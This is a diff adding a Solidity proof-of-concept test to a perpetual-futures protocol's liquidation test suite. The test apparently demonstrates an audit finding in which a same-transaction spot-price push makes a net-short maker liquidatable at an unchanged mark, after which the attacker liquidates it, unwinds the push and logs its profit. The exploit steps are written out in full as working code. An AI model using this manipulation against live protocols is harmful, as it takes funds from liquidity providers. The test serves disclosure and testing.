@@ -15,6 +15,11 @@ import {SafeCastLib} from "@solady/src/utils/SafeCastLib.sol";
 import {FlatFees, FlatMarginRatios, SettableMarginRatios, WidePriceImpact} from "../../utils/PerpTestModules.sol";
 import {TickMath} from "@uniswap/v4-core/src/libraries/TickMath.sol";
 import {LiquidityAmounts as LiqAmts} from "@uniswap/v4-core/test/utils/LiquidityAmounts.sol";
+import {SqrtPriceMath} from "@uniswap/v4-core/src/libraries/SqrtPriceMath.sol";
+import {Fees as ProductionFees} from "../../../src/modules/Fees.sol";
+import {Funding as ProductionFunding} from "../../../src/modules/Funding.sol";
+import {Pricing as ProductionPricing} from "../../../src/modules/Pricing.sol";
+import {PriceImpact as ProductionPriceImpact} from "../../../src/modules/PriceImpact.sol";
 
 contract LiquidateMakerTest is Base {
     using SafeTransferLib for address;
@@ -917,5 +922,149 @@ contract LiquidateMakerTest is Base {
             })
         );
         vm.stopPrank();
+    }
+
+    address internal spotPusher = makeAddr("spotPusher");
+    uint256 internal spotNonce;
+
+    /// PoC (CAI-H): maker health depends on the live AMM price, not only on the mark. For a net-short maker,
+    /// `valPnl` values the position at `(|delta0| - perps(ammPrice)) * mark`, so a same-transaction push inside the
+    /// price-impact band raises the value term while the mark stays fixed. Health drops across the liquidation
+    /// line, the maker is liquidated, and the push is unwound.
+    function test_liquidateMaker_PoC_SpotPushManufacturesLiquidationEligibility() public {
+        uint256 victimId = openNetShortMaker();
+        topUpUntilNotLiquidatable(victimId, 0.9025e6);
+        PositionPreview memory before = perp.previewPosition(victimId);
+        assertFalse(before.liquidatable, "victim is not liquidatable before the push");
+        uint256 healthBefore = uint256(before.equity).fullMulDiv(1e6, before.value);
+
+        deal(USDC, spotPusher, 10_000e6);
+        uint256 startBalance = USDC.balanceOf(spotPusher);
+        uint256 pushId = spotBuyTo(before.markPrice.mulWad(1.019e18), spotPusher);
+
+        PositionPreview memory pushed = perp.previewPosition(victimId);
+        assertEq(pushed.markPrice, before.markPrice, "the mark does not move");
+        assertTrue(pushed.liquidatable, "the push alone makes the victim liquidatable");
+        uint256 healthPushed = uint256(pushed.equity).fullMulDiv(1e6, pushed.value);
+
+        // A net-short maker valued on the uncovered branch cannot improve health by removing part of its range,
+        // so the eligible action is the full liquidation, which converts the residual to a taker.
+        uint128 liquidity = perp.makerDetails(victimId).liquidity;
+        vm.prank(spotPusher);
+        perp.liquidateMaker(victimId, spotPusher, liquidity);
+        assertEq(perp.makerDetails(victimId).liquidity, 0, "victim's range is removed");
+
+        // Unwind back to the mark. The victim's range is gone, so the book is thinner than during the push;
+        // anything left over is valued at the unchanged mark.
+        (, uint160 sqrtPrice,, uint128 active) = perp.poolState();
+        uint256 back = SqrtPriceMath.getAmount0Delta(uint160(before.markPrice.mulSqrt(Q96)), sqrtPrice, active, false);
+        uint256 pushSize = uint256(int256(perp.positions(pushId).delta.amount0()));
+        if (back > pushSize) back = pushSize;
+        vm.prank(spotPusher);
+        perp.adjustTaker(AdjustTakerParams(pushId, 0, -int256(back), 0, type(uint256).max, true, EXPIRE_AFTER));
+        int256 leftover = perp.positionOwner(pushId) == address(0) ? int256(0) : perp.previewPosition(pushId).equity;
+        int256 pusherPnl = int256(USDC.balanceOf(spotPusher)) + leftover - int256(startBalance);
+
+        console2.log("victim equity / value before push", uint256(before.equity), before.value);
+        console2.log("victim equity / value after push ", uint256(pushed.equity), pushed.value);
+        console2.log("victim health before push (1e6)", healthBefore);
+        console2.log("victim health after push  (1e6)", healthPushed);
+        console2.log("mark unchanged", before.markPrice * 1e6 / Q96);
+        console2.log("pusher PnL incl. fee and leftover at mark (USDC atoms)");
+        console2.logInt(pusherPnl);
+        assertLt(healthPushed, healthBefore, "a spot push lowers maker health at a fixed mark");
+    }
+
+    /// Production modules, 2% band and clamp, maker ratios 100/90/80%. Honest ranges span the price and sit on both
+    /// sides of it. The victim deposits a one-sided range above the price; the index then rises 3x and takers buy the pool
+    /// up to it, so the range sells most of its perps and the maker is left net short, valued on the uncovered
+    /// branch of `valPnl`.
+    function openNetShortMaker() internal returns (uint256 victimId) {
+        SettableMarginRatios ratios = new SettableMarginRatios();
+        ratios.setMakerMarginRatios(1e6, 0.9e6, 0.8e6);
+        ratios.setTakerMarginRatios(0.1e6, 0.07e6, 0.04e6);
+        Modules memory m = modules;
+        m.marginRatios = ratios;
+        m.pricing = new ProductionPricing(address(this), 0.02e18);
+        m.priceImpact = new ProductionPriceImpact(address(this), 0.02e18);
+        m.funding = new ProductionFunding(address(this), 0.05e18, 1e18);
+        m.fees = new ProductionFees(
+            address(this),
+            100,
+            1000,
+            ProductionFees.LpFeeConfig({
+                startFee: 5000,
+                targetFee: 100,
+                liquidityDecay: 15000000,
+                volatilityScaler: 200000,
+                maxFeeMultiplier: 1500000
+            }),
+            0.8e18,
+            0.0125e18,
+            0.45e18,
+            5000
+        );
+        perp = Perp(
+            PERP_FACTORY.createPerp(
+                PERP_OWNER, address(marketGovernor), m, EMA_WINDOW, LATENCY, "spotMaker", openWithdrawalConfig()
+            )
+        );
+        spotMaker(36870, 55020, 1e9, 1_000_000e6);
+        spotMaker(30000, 39000, 5e9, 1_000_000e6); // depth below the price backs long closes
+        spotMaker(55020, 60000, 1e10, 1_000_000e6); // depth above the final price backs short closes
+        victimId = spotMaker(39150, 52980, 1e9, 4_000e6);
+        updateBeacon(INITIAL_INDEX * 3);
+        // Active liquidity changes as the buy enters the victim's range, so step until the pool sits at the mark.
+        uint256 mark = perp.previewPosition(victimId).markPrice;
+        for (uint256 i; i < 8; ++i) {
+            (,, uint256 ammPrice,) = perp.poolState();
+            if (ammPrice >= mark.mulWad(0.9999e18)) break;
+            spotBuyTo(mark, makeAddr("buyer"));
+        }
+        (,, uint256 settled,) = perp.poolState();
+        assertApproxEqRel(settled, mark, 0.0001e18, "the pool sits at the mark before the attack");
+    }
+
+    function spotMaker(int24 tickLower, int24 tickUpper, uint128 liquidity, uint128 margin)
+        internal
+        returns (uint256 posId)
+    {
+        address holder = address(uint160(0x5B0000 + ++spotNonce));
+        deal(USDC, holder, margin);
+        vm.startPrank(holder);
+        USDC.safeApprove(address(perp), margin);
+        posId = perp.openMaker(
+            OpenMakerParams(holder, margin, tickLower, tickUpper, liquidity, MAX_AMT0_IN, MAX_AMT1_IN, EXPIRE_AFTER)
+        );
+        vm.stopPrank();
+    }
+
+    /// Buys toward `targetPrice` (X96) in one long opened by `buyer`, sized from the active liquidity.
+    function spotBuyTo(uint256 targetPrice, address buyer) internal returns (uint256 posId) {
+        (, uint160 sqrtPrice,, uint128 liquidity) = perp.poolState();
+        uint160 sqrtTarget = uint160(targetPrice.mulSqrt(Q96));
+        uint256 perps = SqrtPriceMath.getAmount0Delta(sqrtPrice, sqrtTarget, liquidity, false);
+        uint128 margin = uint128(perps.fullMulDiv(targetPrice, Q96) / 5 + 100e6);
+        if (USDC.balanceOf(buyer) < margin) deal(USDC, buyer, margin);
+        vm.startPrank(buyer);
+        USDC.safeApprove(address(perp), type(uint256).max);
+        posId = perp.openTaker(
+            OpenTakerParams(buyer, margin, int256(perps), type(uint256).max, type(uint256).max, EXPIRE_AFTER)
+        );
+        vm.stopPrank();
+    }
+
+    /// Deposits margin until maker health reaches `targetHealth` (1e6 = 100%) and the position is not liquidatable.
+    function topUpUntilNotLiquidatable(uint256 posId, uint256 targetHealth) internal {
+        PositionPreview memory pv = perp.previewPosition(posId);
+        int256 needed = int256(pv.value.fullMulDiv(targetHealth, 1e6)) - pv.equity;
+        address owner = perp.positionOwner(posId);
+        if (needed > 0) {
+            deal(USDC, owner, uint256(needed));
+            vm.startPrank(owner);
+            USDC.safeApprove(address(perp), uint256(needed));
+            perp.adjustMaker(AdjustMakerParams(posId, int128(needed), 0, 0, 0, EXPIRE_AFTER));
+            vm.stopPrank();
+        }
     }
 }
